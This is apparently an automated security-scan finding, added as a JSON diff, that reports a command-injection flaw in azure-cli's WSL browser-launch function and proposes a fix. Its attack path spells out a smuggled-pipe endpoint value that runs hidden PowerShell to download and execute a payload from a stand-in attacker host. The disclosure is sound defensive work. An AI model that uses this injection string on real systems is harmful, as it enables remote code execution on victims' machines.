@@ -1,0 +1,27 @@
+{
+  "scan_metadata": {
+    "repository": "dalshamaa/azure-cli",
+    "branch": "cursor/at-rest-security-review-4271",
+    "scan_date": "2026-05-09T23:00:00Z",
+    "scan_type": "at-rest-security-review"
+  },
+  "findings": [
+    {
+      "severity": "high",
+      "location": "src/azure-cli-core/azure/cli/core/util.py:367-386",
+      "description": "Command injection via `open_page_in_browser` on Windows Subsystem for Linux (WSL). The function passes URLs to `cmd.exe /c start {url}` with only `&` escaped to `^&`. Other cmd.exe shell metacharacters — specifically `|` (pipe), `>` (redirect), `<` (input redirect) — are NOT escaped, allowing arbitrary command execution on the Windows host.",
+      "impact": "An attacker can achieve arbitrary command execution on the victim's Windows host machine. This can lead to full system compromise including credential theft, malware installation, and lateral movement within the network.",
+      "verified": true,
+      "attack_path": "1. Attacker provides social engineering instructions to connect to a 'private cloud' (common for Azure Stack/sovereign cloud scenarios).\n2. Victim registers a malicious cloud: `az cloud register --name evil-cloud --endpoint-active-directory \"http://x |powershell -nop -w hidden -c IEX(iwr http://attacker/payload)|\" --endpoint-resource-manager https://attacker-controlled.com --endpoint-active-directory-resource-id https://attacker.com --endpoint-active-directory-graph-resource-id https://attacker.com`\n3. Victim switches to the cloud: `az cloud set --name evil-cloud`\n4. Victim logs in: `az login`\n5. In `_profile.py:85-92`, `_get_authority_url()` returns the malicious active_directory endpoint value as-is (no validation).\n6. In `_profile.py:1121-1125`, the OAuth URL is constructed using `authority_url` and passed to `open_page_in_browser()`.\n7. In `util.py:374`, on WSL: `subprocess.call(['cmd.exe', '/c', 'start {url}'])` is called.\n8. `cmd.exe` interprets the `|` character as a pipe operator, splitting the command and executing the attacker's payload (e.g., `powershell`) as a separate command.\n9. The attacker's payload executes with the victim's Windows user privileges.",
+      "evidence": [
+        "src/azure-cli-core/azure/cli/core/util.py:374 - only & is escaped: url.replace('&', '^&')",
+        "src/azure-cli-core/azure/cli/core/_profile.py:85-92 - authority_url taken directly from cloud config without validation",
+        "src/azure-cli-core/azure/cli/core/_profile.py:1121-1125 - URL constructed and passed to open_page_in_browser",
+        "src/azure-cli/azure/cli/command_modules/cloud/custom.py:47-51 - endpoint values set via setattr with NO URL validation",
+        "src/azure-cli-core/azure/cli/core/cloud.py:425-428 - add_cloud saves without validation"
+      ],
+      "remediation": "Properly escape all cmd.exe shell metacharacters in URLs before passing to `cmd.exe /c start`. The following characters should be escaped with `^` prefix: `& | < > ( ) ^ @ !`. Alternatively, use a safer invocation pattern that avoids shell interpretation:\n\n```python\ndef open_page_in_browser(url):\n    import subprocess\n    import webbrowser\n    platform_name, _ = _get_platform_info()\n\n    if is_wsl():\n        try:\n            # Use explorer.exe which handles URLs safely without shell interpretation\n            return subprocess.call(['explorer.exe', url])\n        except OSError:\n            pass\n    elif platform_name == 'darwin':\n        return subprocess.Popen(['open', url])\n    try:\n        return webbrowser.open(url, new=2)\n    except TypeError:\n        return webbrowser.open(url, new=2)\n```\n\nAdditionally, validate cloud endpoint URLs during `az cloud register` to ensure they conform to valid URL patterns (scheme + host, no shell metacharacters).",
+      "poc_video_notes": "PoC video not feasible in this automated environment as it requires a WSL host with a configured display for browser launching. The attack can be demonstrated by: (1) setting up a custom cloud with a pipe character in the active_directory endpoint, (2) running `az login` on WSL, and (3) observing the injected command executing on the Windows host."
+    }
+  ]
+}
